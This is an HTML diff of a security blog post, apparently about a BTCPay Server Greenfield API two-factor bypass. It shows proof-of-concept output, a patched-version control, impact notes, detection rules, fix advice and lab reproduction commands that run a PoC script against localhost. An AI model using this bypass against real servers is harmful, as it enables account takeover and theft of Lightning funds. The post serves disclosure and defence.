-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">TEST EXECUTION  (expect HTTP 200 = bypass on the vulnerable target)</span><br><span class="line">  round  1/5  -&gt;  HTTP 200  [BYPASS]</span><br><span class="line">  round  2/5  -&gt;  HTTP 200  [BYPASS]</span><br><span class="line">  round  3/5  -&gt;  HTTP 200  [BYPASS]</span><br><span class="line">  round  4/5  -&gt;  HTTP 200  [BYPASS]</span><br><span class="line">  round  5/5  -&gt;  HTTP 200  [BYPASS]</span><br><span class="line">VERDICT</span><br><span class="line">  [+] VULNERABLE  -  2FA bypass succeeded 5/5 rounds (100%)</span><br></pre></td></tr></table></figure>
+<pre><code class="highlight plaintext">TEST EXECUTION  (expect HTTP 200 = bypass on the vulnerable target)
+  round  1/5  -&gt;  HTTP 200  [BYPASS]
+  round  2/5  -&gt;  HTTP 200  [BYPASS]
+  round  3/5  -&gt;  HTTP 200  [BYPASS]
+  round  4/5  -&gt;  HTTP 200  [BYPASS]
+  round  5/5  -&gt;  HTTP 200  [BYPASS]
+VERDICT
+  [+] VULNERABLE  -  2FA bypass succeeded 5/5 rounds (100%)</code></pre>
 
 <h2 id="negative-control"><a href="#negative-control" class="headerlink" title="Negative control"></a>Negative control</h2><p>The identical request against patched v2.4.2:</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">NEGATIVE CONTROL (patched target - identical request)</span><br><span class="line">  http://127.0.0.1:18081/api/v1/users/me  -&gt;  HTTP 401</span><br><span class="line">  body: &#123;&quot;code&quot;:&quot;unauthenticated&quot;,&quot;message&quot;:&quot;Cannot use Basic authentication</span><br><span class="line">         when multi-factor is enabled.&quot;&#125;</span><br><span class="line">  patched rejection: CONFIRMED  (PR #7491 2FA gate)</span><br></pre></td></tr></table></figure>
+<pre><code class="highlight plaintext">NEGATIVE CONTROL (patched target - identical request)
+  http://127.0.0.1:18081/api/v1/users/me  -&gt;  HTTP 401
+  body: &#123;&quot;code&quot;:&quot;unauthenticated&quot;,&quot;message&quot;:&quot;Cannot use Basic authentication
+         when multi-factor is enabled.&quot;&#125;
+  patched rejection: CONFIRMED  (PR #7491 2FA gate)</code></pre>
 
 <p>The fix works. The rejection message is the exact string introduced in PR #7491.</p>
 <h2 id="honest-impact-assessment"><a href="#honest-impact-assessment" class="headerlink" title="Honest impact assessment"></a>Honest impact assessment</h2><p>I want to be specific about what I proved and what I didn’t.</p>
 <p>The bypass gives an attacker with stolen credentials full <code>Unrestricted</code> Greenfield API access. For a server-admin account, that means every endpoint on the server. I confirmed this by reaching the server-admin-only <code>/api/v1/users</code> endpoint (lists all accounts) via the bypass.</p>
 <p>The Lightning endpoints are reachable past authentication. In the wild, attackers reportedly used this to extract LND macaroons and drain channels. I did not configure a Lightning node in my lab, so I did not extract a macaroon or move funds. The README claims table marks this as <strong>“Not proven”</strong> — the endpoint is reachable (auth passes), but the consequential step of credential extraction and fund movement was not exercised.</p>
-<table>
+<div class="table"><table>
 <thead>
 <tr>
 <th>Claim</th>
@@ -347,14 +180,14 @@
 <td>Patched v2.4.2 blocks the bypass</td>
 <td><strong>Confirmed</strong></td>
 </tr>
-</tbody></table>
+</tbody></table></div>
 <h2 id="detection"><a href="#detection" class="headerlink" title="Detection"></a>Detection</h2><p>I wrote Suricata and Sigma rules to detect exploitation. The Suricata rules (SIDs 9100001–9100003) fire on HTTP Basic auth to Greenfield API paths, with elevated severity for server-admin and Lightning endpoints. I validated them against the live PCAP using <code>jasonish/suricata</code> — all rules fire correctly.</p>
 <p>The Sigma rules target reverse-proxy access logs (BTCPay’s own app log doesn’t record Greenfield auth decisions at default verbosity — I checked). The rules include the nginx <code>log_format</code> directive needed to capture the Authorization scheme.</p>
 <p>Both rule sets and the PCAP are in the <a target="_blank" rel="noopener" href="https://github.com/al4n4n/achilles-heel/blob/main/btcpay-greenfield-2fa-bypass/README.md">repo</a>.</p>
 <h2 id="the-fix"><a href="#the-fix" class="headerlink" title="The fix"></a>The fix</h2><p><strong>Upgrade to BTCPay Server 2.4.2 or later.</strong> The upgrade also requires NBXplorer 2.6.10.</p>
 <p>Patching alone is not enough if credentials were already stolen. BTCPay’s own advisory was explicit about this: rotate LND macaroons, CLN runes, and any API keys that may have been exposed. The bypass let attackers extract credentials that survive a software update.</p>
 <p>For defense in depth: use scoped API keys instead of Basic auth for all Greenfield integrations. v2.4.2 disables Basic auth by default for established accounts (PR #7492), but the opt-in exists and some workflows may re-enable it.</p>
-<h2 id="timeline"><a href="#timeline" class="headerlink" title="Timeline"></a>Timeline</h2><table>
+<h2 id="timeline"><a href="#timeline" class="headerlink" title="Timeline"></a>Timeline</h2><div class="table"><table>
 <thead>
 <tr>
 <th>Date</th>
@@ -377,97 +210,30 @@
 <td>2026-11-04</td>
 <td>This write-up published</td>
 </tr>
-</tbody></table>
+</tbody></table></div>
 <p>No CVE ID or GitHub Security Advisory was published by the vendor.</p>
-<h2 id="reproduction"><a href="#reproduction" class="headerlink" title="Reproduction"></a>Reproduction</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">git <span class="built_in">clone</span> https://github.com/al4n4n/achilles-heel.git &amp;&amp; <span class="built_in">cd</span> achilles-heel/btcpay-greenfield-2fa-bypass</span><br><span class="line"><span class="built_in">cd</span> btcpay-greenfield-2fa-bypass</span><br><span class="line">python3 setup.py                    <span class="comment"># boots lab, provisions TOTP 2FA</span></span><br><span class="line">python3 check.py  --url http://127.0.0.1:8080 --user admin@lab.local --password <span class="string">&#x27;Lab-Passw0rd!2026&#x27;</span></span><br><span class="line">python3 poc.py    --url http://127.0.0.1:8080 --user admin@lab.local --password <span class="string">&#x27;Lab-Passw0rd!2026&#x27;</span></span><br><span class="line">python3 verify.py --url http://127.0.0.1:8080 --fixed-url http://127.0.0.1:8081 \</span><br><span class="line">                  --user admin@lab.local --password <span class="string">&#x27;Lab-Passw0rd!2026&#x27;</span> --rounds 5</span><br><span class="line">python3 setup.py --teardown</span><br></pre></td></tr></table></figure>
+<h2 id="reproduction"><a href="#reproduction" class="headerlink" title="Reproduction"></a>Reproduction</h2><pre><code class="highlight bash">git <span class="built_in">clone</span> https://github.com/al4n4n/achilles-heel.git &amp;&amp; <span class="built_in">cd</span> achilles-heel/btcpay-greenfield-2fa-bypass
+<span class="built_in">cd</span> btcpay-greenfield-2fa-bypass
+python3 setup.py                    <span class="comment"># boots lab, provisions TOTP 2FA</span>
+python3 check.py  --url http://127.0.0.1:8080 --user admin@lab.local --password <span class="string">&#x27;Lab-Passw0rd!2026&#x27;</span>
+python3 poc.py    --url http://127.0.0.1:8080 --user admin@lab.local --password <span class="string">&#x27;Lab-Passw0rd!2026&#x27;</span>
+python3 verify.py --url http://127.0.0.1:8080 --fixed-url http://127.0.0.1:8081 \
+                  --user admin@lab.local --password <span class="string">&#x27;Lab-Passw0rd!2026&#x27;</span> --rounds 5
+python3 setup.py --teardown</code></pre>
 
 <p>Every claim in this post can be verified by running these commands. The scripts use only Python stdlib.</p>
 
-    </div>
+</article>
+<p class="next">Next: <a href="/CVE-2026-139968-Movable-Type-Data-API-Perl-Code-Injection/">One GET Request Ran My Perl Code in Movable Type, With the Data API Off for the Site</a></p>
 
-    
-    
-    
-
-    <footer class="post-footer">
-<nav class="read-next" aria-label="Read next">
-  <strong>Read next</strong>
-  <ul>
-    <li><a href="/CVE-2026-139968-Movable-Type-Data-API-Perl-Code-Injection/">One GET Request Ran My Perl Code in Movable Type, With the Data API Off for the Site (CVE-2026-139968)</a></li>
-    <li><a href="/CVE-2026-142621-Grafana-SQL-Expressions-Race-Condition/">Two SQL Queries That Crash Grafana 13.4.0 (CVE-2026-142621)</a></li>
-    <li><a href="/CVE-2026-151084-GitLab-ExifTool-Eval-Injection/">I Uploaded a JPEG to GitLab and It Ran My Perl Code (CVE-2026-151084)</a></li>
-  </ul>
-</nav>
-          <div class="post-tags">
-              <a href="/tags/Vulnerability-Analysis/" rel="tag"># Vulnerability Analysis</a>
-              <a href="/tags/Proof-of-Concept/" rel="tag"># Proof of Concept</a>
-              <a href="/tags/BTCPay-Server/" rel="tag"># BTCPay Server</a>
-              <a href="/tags/Authentication-Bypass/" rel="tag"># Authentication Bypass</a>
-              <a href="/tags/CWE-287/" rel="tag"># CWE-287</a>
-              <a href="/tags/Two-Factor-Authentication/" rel="tag"># Two-Factor Authentication</a>
-              <a href="/tags/Bitcoin/" rel="tag"># Bitcoin</a>
-              <a href="/tags/Lightning-Network/" rel="tag"># Lightning Network</a>
-              <a href="/tags/API-Security/" rel="tag"># API Security</a>
-              <a href="/tags/Detection-Rules/" rel="tag"># Detection Rules</a>
-          </div>
-
-        
-
-          <div class="post-nav">
-            <div class="post-nav-item">
-                <a href="/CVE-2026-110186-Langflow-Code-Injection-pydoc-Scanner-Bypass/" rel="prev" title="CVE-2026-110186: The Scanner That Forgot About pydoc">
-                  <i class="fa fa-angle-left"></i> CVE-2026-110186: The Scanner That Forgot About pydoc
-                </a>
-            </div>
-            <div class="post-nav-item">
-                <a href="/CVE-2026-125350-Chrome-libxslt-UAF-Pattern-Cache-Reentrancy/" rel="next" title="CVE-2026-125350: A Chrome Renderer Crash From an XSLT Stylesheet">
-                  CVE-2026-125350: A Chrome Renderer Crash From an XSLT Stylesheet <i class="fa fa-angle-right"></i>
-                </a>
-            </div>
-          </div>
-    </footer>
-  </article>
-</div>
-
-
-
-
-
-
-</div>
-  </main>
-
-  <footer class="footer">
-    <div class="footer-inner">
-
-  <div class="copyright">
-    &copy; 
-    <span itemprop="copyrightYear">2026</span>
-    <span class="with-love">
-      <i class="fa fa-heart"></i>
-    </span>
-    <span class="author" itemprop="copyrightHolder">Al4n "Dadb0d" 4n</span>
-  </div>
-  <div class="powered-by">Powered by <a href="https://hexo.io/" rel="noopener" target="_blank">Hexo</a> & <a href="https://theme-next.js.org/" rel="noopener" target="_blank">NexT.Gemini</a>
-  </div>
-
-    </div>
-  </footer>
-
-  
-  <div class="toggle sidebar-toggle" role="button">
-    <span class="toggle-line"></span>
-    <span class="toggle-line"></span>
-    <span class="toggle-line"></span>
-  </div>
-  <div class="back-to-top" role="button" aria-label="Back to top">
-    <i class="fa fa-arrow-up fa-lg"></i>
-    <span>0%</span>
-  </div>
-
-<noscript>
-  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
-</noscript>
+</main>
+<dialog id="search" aria-label="Search" data-index="/search.json">
+  <form>
+    <input type="search" aria-label="Search posts" placeholder="Search titles, CVE numbers and text" autocomplete="off" spellcheck="false" autofocus>
+    <p role="status"></p>
+    <ul></ul>
+  </form>
+</dialog>
 
 </body>
 </html>
